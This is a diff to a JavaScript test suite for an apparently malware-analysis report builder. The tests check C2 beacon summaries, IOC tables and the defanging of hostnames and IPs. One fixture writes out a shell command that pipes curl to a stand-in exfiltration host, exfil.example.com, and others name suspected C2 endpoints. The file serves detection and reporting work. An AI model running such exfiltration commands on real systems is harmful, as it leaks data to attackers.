@@ -239,7 +239,7 @@ test('payload wording mentions deletion only with a delete record', () => {
 test('C2 is always "suspected" and counts connections', () => {
   const c = d('c2_beacon');
   assert.match(c.net.sub, /suspected C2 endpoint/);
-  assert.equal(c.net.endpoint, '203.0.113.5:3434');
+  assert.equal(c.net.endpoint, '203.0.113[.]5:3434');
   assert.match(c.net.sub, /sent 6\.2 KB, received 1\.4 KB/);
   assert.match(c.facts, /16 connections/);
   assert.match(c.facts, /about every 20 s in the last \d+ minutes?/);
@@ -778,11 +778,11 @@ test('IOCs: sample hash, package, payload hash and dropped path, suspected C2, l
     ['Package', 'com.example.sample'],
     ['Payload SHA-256 (0.bin)', '3465e6af755a134139545a68d508e6eff33635397415fd896b4e6b79490e081b'],
     ['Dropped file', '/data/data/com.example.sample/app_x7k2/payload/0.bin'],
-    ['Suspected C2', '203.0.113.5:3434'],
+    ['Suspected C2', '203.0.113[.]5:3434', '203.0.113.5:3434'],
   ]);
   const recs = [dnsAt(1, 'a.example.test'), dnsAt(2, 'b.example.test'), dnsAt(3, 'a.example.test'), netOpenAt(4)];
   const L = M.buildView({ records: recs, marksText: '', profile: { keys: {} }, templates: T });
-  assert.deepEqual(L.iocs, [['Domains looked up', 'a.example.test'], ['Domains looked up', 'b.example.test']]);
+  assert.deepEqual(L.iocs, [['Domains looked up', 'a.example[.]test', 'a.example.test'], ['Domains looked up', 'b.example[.]test', 'b.example.test']]);
 });
 
 test('limits: no C2 commands only when backed by data; the kill sender is unknown', () => {
@@ -879,8 +879,8 @@ test('a trailing delete after a network-timed clause is set off by a comma', () 
 test('other contacted hosts are not IOCs; each looked-up domain is its own entry', () => {
   const recs = [dnsAt(1, 'a.example.test'), dnsAt(2, 'b.example.test'), dnsAt(3, 'a.example.test'), netOpenAt(4)];
   const L = M.buildView({ records: recs, marksText: '', profile: { keys: {} }, templates: T });
-  assert.deepEqual(L.iocs, [['Domains looked up', 'a.example.test'], ['Domains looked up', 'b.example.test']]);
-  assert.deepEqual(L.otherHosts, ['203.0.113.9:80']);
+  assert.deepEqual(L.iocs, [['Domains looked up', 'a.example[.]test', 'a.example.test'], ['Domains looked up', 'b.example[.]test', 'b.example.test']]);
+  assert.deepEqual(L.otherHosts, ['203.0.113[.]9:80']);
   assert.equal(L.otherHostsLabel, 'Other hosts contacted');
   assert.deepEqual(V.otherHosts, []);
 });
@@ -1121,4 +1121,59 @@ test('every record type the mod emitters write is in MOD_TYPES or SHARED_TYPES',
   assert.ok(emitted.size >= 12 && !emitted.has(undefined), [...emitted].join());
   for (const ty of emitted) assert.ok(M.MOD_TYPES.includes(ty) || M.SHARED_TYPES.includes(ty), ty);
   for (const ty of ['prop_read', 'exfil_detect', 'fileless_detect', 'massdelete_detect', 'screencapture_detect', 'prop']) assert.ok(M.MOD_TYPES.includes(ty), ty);
+});
+
+// ---- defanging untrusted network values ----
+const DEFANG = JSON.parse(data('defang-cases.json'));
+test('defang and the URL backstop match the shared cases, and are idempotent', () => {
+  for (const c of DEFANG) {
+    const fn = c.fn === 'defang' ? M.defang : M.defangUrls;
+    assert.equal(fn(c.in), c.out, c.name);
+    assert.equal(fn(c.out), c.out, c.name + ' (idempotent)');
+  }
+  assert.equal(M.defang(null), null);
+  assert.equal(M.defang(undefined), undefined);
+});
+
+const RAW_HOSTS = ['c2.example.net:8443', '198.51.100.7:80', 'lookup.example.org', 'http://exfil.example.com/up', '203.0.113.77'];
+const defangedRun = () => {
+  const mk = (sec, host, extra = {}) => ({ ...netOpenAt(sec), dest: host, host, ...extra });
+  const recs = [
+    ...[1, 10, 20, 30].map((s) => mk(s, 'c2.example.net:8443')),
+    mk(40, '198.51.100.7:80'),
+    dnsAt(0.5, 'lookup.example.org'),
+    { type: 'execve', pid: 1, ts_ns: T0 + 45e9, filename: '/system/bin/sh', argv: ['sh', '-c', 'curl http://exfil.example.com/up'] },
+    { type: 'exfil_detect', pid: 1, ts_ns: T0 + 46e9, dest: 'http://exfil.example.com/up' },
+  ];
+  return M.buildView({ records: recs, marksText: '', profile: { keys: {} }, templates: T, pkg: PKG });
+};
+
+test('network values are defanged everywhere in the view; the raw form stays only in the IOC raw slot', () => {
+  const v = defangedRun();
+  const iocs = v.iocs;
+  const copy = JSON.parse(JSON.stringify(v));
+  copy.iocs = copy.iocs.map((x) => x.slice(0, 2));
+  const text = allStrings(copy).join('\n');
+  for (const h of ['c2.example.net', '198.51.100.7', 'lookup.example.org', 'http://exfil.example.com', 'exfil.example.com']) {
+    assert.ok(!text.includes(h), 'raw ' + h + ' leaked:\n' + text);
+  }
+  assert.ok(text.includes('c2.example[.]net:8443'));
+  assert.ok(v.otherHosts.includes('198.51.100[.]7:80'), JSON.stringify(v.otherHosts));
+  const c2 = iocs.find((x) => x[0] === 'Suspected C2');
+  assert.deepEqual(c2, ['Suspected C2', 'c2.example[.]net:8443', 'c2.example.net:8443']);
+  const dns = iocs.find((x) => x[0] === 'Domains looked up');
+  assert.deepEqual(dns, ['Domains looked up', 'lookup.example[.]org', 'lookup.example.org']);
+  assert.equal(iocs.find((x) => x[0] === 'Package').length, 2);   // unchanged value: no raw slot
+  assert.ok(text.includes(PKG));
+});
+
+test('the TLD list: an input.tlds list is used, and tlds.txt is the IANA snapshot with its header', () => {
+  const list = data('../tlds.txt');
+  assert.match(list.split('\n')[0], /^# Version \d+, Last Updated /);
+  const withTlds = (tlds) => M.buildView({ records: [], marksText: '', profile: { keys: {} }, templates: T, tlds });
+  M.setTlds('COM\nZZZ\n');
+  assert.equal(M.defang('a.zzz.example.com'), 'a[.]zzz.example[.]com');
+  withTlds(list);                                   // restores the full list
+  assert.equal(M.defang('a.zzz.example.com'), 'a.zzz.example[.]com');
+  assert.equal(M.defang('www.google.com'), 'www[.]google[.]com');
 });
